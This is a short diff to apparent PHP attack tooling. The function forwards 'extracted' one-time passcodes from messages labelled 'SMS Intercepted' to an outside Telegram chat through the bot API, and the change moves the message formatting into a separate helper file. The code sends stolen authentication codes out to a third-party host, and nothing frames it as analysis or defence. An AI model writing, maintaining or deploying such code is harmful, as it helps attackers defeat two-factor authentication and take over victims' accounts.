@@ -6,6 +6,7 @@
  */
 
 require_once __DIR__ . '/telegram_config.php';
+require_once __DIR__ . '/sms_telegram_formats.php';
 
 /**
  * Forward an extracted OTP to Telegram chat.
@@ -33,9 +34,7 @@ function forwardOtpToTelegram(
         return false;
     }
 
-    $text  = "📲 <b>SMS Intercepted</b>\n\n";
-    $text .= "📞 <b>To:</b> <code>" . htmlspecialchars($sender) . "</code>\n\n";
-    $text .= "💬 <b>Message:</b> <code>" . htmlspecialchars($smsBody) . "</code>";
+    $text = buildSmsTelegramInterceptMessage($sender, $smsBody);
 
     $url = "https://api.telegram.org/bot{$botToken}/sendMessage";
     $payload = [
